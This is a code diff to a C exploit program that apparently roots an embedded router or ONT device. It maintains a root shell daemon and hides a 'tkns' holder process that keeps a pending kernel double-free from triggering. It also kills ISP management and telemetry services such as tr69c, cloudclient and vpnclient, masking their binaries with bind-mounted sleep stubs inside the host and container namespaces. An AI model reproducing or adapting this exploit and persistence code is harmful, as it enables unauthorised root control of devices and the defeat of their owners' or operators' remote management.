@@ -12,9 +12,12 @@
  *   exp                 # interactive root shell
  *   exp -c 'cmd ...'    # one command as root
  *
- * Later runs skip the exploit and connect straight to the daemon.  The
- * daemon survives the telnet session; killing it would release the netns
- * and trigger the pending double-free, so leave it alone until reboot.
+ * Later runs skip the exploit and connect straight to the daemon.  On a
+ * build change the old daemon hands the netns fd to the new one and exits;
+ * a tiny "tkns" helper sharing the old address space stays alive to keep
+ * the netns, IPC namespace, and fake tc_action objects pinned.  Killing
+ * tkns would release that state and trigger the pending double-free, so
+ * leave it alone until reboot.
  */
 #define _GNU_SOURCE
 
@@ -35,7 +38,9 @@
 #include <sys/ioctl.h>
 #include <sys/ipc.h>
 #include <sys/mman.h>
+#include <sys/mount.h>
 #include <sys/msg.h>
+#include <sys/prctl.h>
 #include <sys/socket.h>
 #include <sys/stat.h>
 #include <sys/syscall.h>
@@ -71,6 +76,7 @@ extern char **environ;
 
 static int nlfd = -1;
 static int daemon_netfd = -1;
+static int daemon_can_exit;
 static int qs[NQUEUES];
 
 struct fake_action {
@@ -577,19 +583,6 @@ static void kill_name(const char *name)
     closedir(d);
 }
 
-static int file_exists(const char *path)
-{
-    return access(path, F_OK) == 0;
-}
-
-static void touch_once(const char *path)
-{
-    int fd = open(path, O_WRONLY | O_CREAT | O_CLOEXEC, 0600);
-
-    if (fd >= 0)
-        close(fd);
-}
-
 /* One-time endpoint blanking.  The recurring process kill is the daemon
  * watchdog below. */
 static void telemetry_blank(void)
@@ -611,22 +604,94 @@ static void telemetry_pass(void)
     static const char *names[] = {
         "cloudclient", "opmaintainv3", "xrobotv3", "u01v3", "b01odmv3",
         "inter_conndv3", "diagterm", "ommonitord", "ontLoader",
-        "loader.sh", "vpnclient",
+        "loader.sh", "vpnclient", "tr69c", "ta.bin", "collector.bin",
+        "qtask.sh",
     };
     size_t i;
 
     for (i = 0; i < sizeof(names) / sizeof(names[0]); i++)
         kill_name(names[i]);
+}
 
-    /* tr69c only after a LOID/config apply.  The marker lives in tmpfs;
-     * /data is a 2 MB jffs2 and must not be written repeatedly. */
-    if (file_exists("/tmp/.tewakill-tr069-done") ||
-        file_exists("/data/Tr69DownWanInfo") ||
-        file_exists("/var/RegDowned")) {
-        if (file_exists("/var/RegDowned") &&
-            !file_exists("/tmp/.tewakill-tr069-done"))
-            touch_once("/tmp/.tewakill-tr069-done");
-        kill_name("tr69c");
+/*
+ * Mask the management binaries with a tiny sleeping stub.  The managers
+ * (smd/procd) still see a live child and stop respawning the real thing;
+ * the real process is then killed, so its memory is released.  The host
+ * tr69c mask is a runtime bind mount.  cloudclient/vpnclient live in the
+ * SAF container mount namespace, so enter it with setns(2) and bind-mount
+ * the same stub over the two paths; no lxc-attach.
+ */
+static void write_stub(const char *path)
+{
+    static const char stub[] =
+        "#!/bin/sh\n"
+        "exec /bin/sleep 315360000\n";
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0755);
+
+    if (fd < 0)
+        return;
+    (void)write(fd, stub, sizeof(stub) - 1);
+    close(fd);
+    (void)chmod(path, 0755);
+}
+
+static void telemetry_mask(void)
+{
+    const char *mask = "/opt/upt/apps/apps/opt/tewakill/telemetry-mask";
+    int hostfd, contfd;
+    pid_t procd = -1;
+    DIR *d;
+    struct dirent *de;
+    struct stat hst, cst;
+
+    write_stub(mask);
+
+    /* tr69c is a host binary in the read-only squashfs. */
+    (void)mount(mask, "/bin/tr69c", NULL, MS_BIND, NULL);
+
+    /* Find the SAF container's procd, then enter only its mount namespace
+     * for two bind mounts.  No lxc-attach and no persistent overlay files. */
+    if (stat("/proc/1/ns/mnt", &hst) != 0)
+        return;
+    d = opendir("/proc");
+    if (!d)
+        return;
+    while ((de = readdir(d)) != NULL) {
+        char comm[64], path[64];
+
+        if (!isdigit((unsigned char)de->d_name[0]))
+            continue;
+        if (proc_comm((pid_t)atoi(de->d_name), comm, sizeof(comm)) != 0 ||
+            strcmp(comm, "procd") != 0)
+            continue;
+        snprintf(path, sizeof(path), "/proc/%s/ns/mnt", de->d_name);
+        if (stat(path, &cst) == 0 && cst.st_ino != hst.st_ino) {
+            procd = (pid_t)atoi(de->d_name);
+            break;
+        }
+    }
+    closedir(d);
+    if (procd < 0)
+        return;
+
+    {
+        char path[64];
+
+        snprintf(path, sizeof(path), "/proc/%ld/ns/mnt", (long)procd);
+        hostfd = open("/proc/1/ns/mnt", O_RDONLY | O_CLOEXEC);
+        contfd = open(path, O_RDONLY | O_CLOEXEC);
+        if (hostfd >= 0 && contfd >= 0 &&
+            setns(contfd, CLONE_NEWNS) == 0) {
+            (void)mount("/opt/tewakill/telemetry-mask", "/sbin/cloudclient",
+                        NULL, MS_BIND, NULL);
+            (void)mount("/opt/tewakill/telemetry-mask", "/usr/sbin/vpnclient",
+                        NULL, MS_BIND, NULL);
+            (void)setns(hostfd, CLONE_NEWNS);
+        }
+        if (hostfd >= 0)
+            close(hostfd);
+        if (contfd >= 0)
+            close(contfd);
     }
 }
 
@@ -646,14 +711,18 @@ static void telemetry_watch(void)
 
             buf[n] = '\0';
             old = strtol(buf, NULL, 10);
-            if (old > 1 && kill((pid_t)old, 0) == 0)
-                return;
+            /* A new daemon must not reuse the previous build's watcher:
+             * its kill list and binary are stale.  Replace it. */
+            if (old > 1 && (pid_t)old != getpid())
+                (void)kill((pid_t)old, SIGKILL);
         }
     }
 
     pid = fork();
     if (pid != 0)
         return;
+
+    (void)prctl(PR_SET_NAME, "tktele", 0, 0, 0);
 
     fd = open("/var/tmp/tewakill-tele.pid",
               O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
@@ -1055,8 +1124,12 @@ static void rootd_run(int conn)
         return;
 
     if (strcmp(line, "NETFD") == 0) {
-        if (daemon_netfd >= 0)
-            (void)send_fd(conn, daemon_netfd);
+        if (daemon_netfd >= 0 && send_fd(conn, daemon_netfd) == 0) {
+            pid_t p = getppid();
+
+            if (p > 1)
+                (void)kill(p, SIGUSR1);
+        }
         return;
     }
 
@@ -1234,6 +1307,105 @@ static void write_build_hash(unsigned long long h)
     fclose(f);
 }
 
+/* ---------- namespace holder ---------- */
+
+/*
+ * The daemon must keep the exploited netns and IPC namespace alive, but it
+ * does not need to keep the whole rootd/dropbear process around.  Move those
+ * references into a tiny helper that shares this process's address space
+ * (CLONE_VM), so the fake tc_action objects stay mapped, then the old daemon
+ * can exit after handing the netns fd to the new one.
+ */
+struct ns_hold_arg {
+    int netfd;
+    int ipcfd;
+    int readyfd;
+};
+
+static int ns_holder(void *arg)
+{
+    struct ns_hold_arg *a = arg;
+    int fd;
+
+    (void)prctl(PR_SET_NAME, "tkns", 0, 0, 0);
+    signal(SIGHUP, SIG_IGN);
+    signal(SIGINT, SIG_IGN);
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGPIPE, SIG_IGN);
+    for (fd = 3; fd < 1024; fd++) {
+        if (fd != a->netfd && fd != a->ipcfd && fd != a->readyfd)
+            close(fd);
+    }
+    (void)write(a->readyfd, "1", 1);
+    close(a->readyfd);
+    for (;;)
+        pause();
+    return 0;
+}
+
+static int start_ns_holder(int netfd)
+{
+    struct ns_hold_arg *a;
+    void *stack;
+    int pfd[2], ipcfd, ok = 0;
+    char c = 0;
+    pid_t pid;
+    struct pollfd p;
+
+    if (daemon_can_exit)
+        return 0;
+    if (pipe(pfd) != 0)
+        return -1;
+    a = mmap(NULL, sizeof(*a), PROT_READ | PROT_WRITE,
+             MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+    stack = mmap(NULL, 64 * 1024, PROT_READ | PROT_WRITE,
+                 MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    ipcfd = open("/proc/self/ns/ipc", O_RDONLY | O_CLOEXEC);
+    if (a == MAP_FAILED || stack == MAP_FAILED || ipcfd < 0) {
+        if (a != MAP_FAILED)
+            munmap(a, sizeof(*a));
+        if (stack != MAP_FAILED)
+            munmap(stack, 64 * 1024);
+        if (ipcfd >= 0)
+            close(ipcfd);
+        close(pfd[0]);
+        close(pfd[1]);
+        return -1;
+    }
+
+    a->netfd = netfd;
+    a->ipcfd = ipcfd;
+    a->readyfd = pfd[1];
+
+    pid = clone(ns_holder, (char *)stack + 64 * 1024,
+                CLONE_VM | SIGCHLD, a);
+    close(pfd[1]);
+    if (pid < 0) {
+        close(pfd[0]);
+        close(ipcfd);
+        return -1;
+    }
+
+    p.fd = pfd[0];
+    p.events = POLLIN;
+    p.revents = 0;
+    if (poll(&p, 1, 3000) > 0 && read(pfd[0], &c, 1) == 1 && c == '1')
+        ok = 1;
+    close(pfd[0]);
+    if (ok) {
+        daemon_can_exit = 1;
+        return 0;
+    }
+    return -1;
+}
+
+static void daemon_exit_signal(int sig)
+{
+    (void)sig;
+    if (daemon_can_exit)
+        _exit(0);
+}
+
 /* Replace a daemon without re-exploiting: keep the netns fd received over
  * SCM_RIGHTS, start dropbear/rootd in the new build. */
 static int start_daemon_fd(int fd)
@@ -1284,7 +1456,10 @@ static int start_daemon_fd(int fd)
             close(devnull);
     }
 
+    (void)start_ns_holder(daemon_netfd);
+    signal(SIGUSR1, daemon_exit_signal);
     kill_name("dropbear");
+    telemetry_mask();
     telemetry_watch();
     (void)start_dropbear();
     rootd_serve();
@@ -1362,7 +1537,10 @@ static int start_daemon(void)
             }
             write_build_hash(build_hash());
             daemon_netfd = holdfd;
+            (void)start_ns_holder(daemon_netfd);
+            signal(SIGUSR1, daemon_exit_signal);
             kill_name("dropbear");
+            telemetry_mask();
             telemetry_watch();
             (void)start_dropbear();
             rootd_serve();
@@ -1589,8 +1767,8 @@ int main(int argc, char **argv)
     bh = build_hash();
 
     /* Same build: reuse the existing daemon, do not re-open the exploit.
-     * Different build: take its netns fd over the UDS and start a new
-     * daemon without re-exploiting.  The old daemon is left alive. */
+     * Different build: take its netns fd over the UDS, start a new daemon,
+     * and let the old one exit after leaving a tkns holder. */
     if (build_hash_same(bh) || access(BUILD_FILE, F_OK) != 0) {
         rc = rootd_client(argc, argv, 1);
         if (rc == 0)
@@ -1612,8 +1790,8 @@ int main(int argc, char **argv)
     }
 
     /* No old daemon, no fd handover, or handover failed: normal exploit.
-     * An old daemon may still be alive; its netns fd is still held, so
-     * leaving it alone cannot trigger the pending double-free. */
+     * An old daemon may still be alive; its netns fd or tkns holder is
+     * still held, so leaving it alone cannot trigger the pending double-free. */
     if (start_daemon() != 0)
         return 1;
 
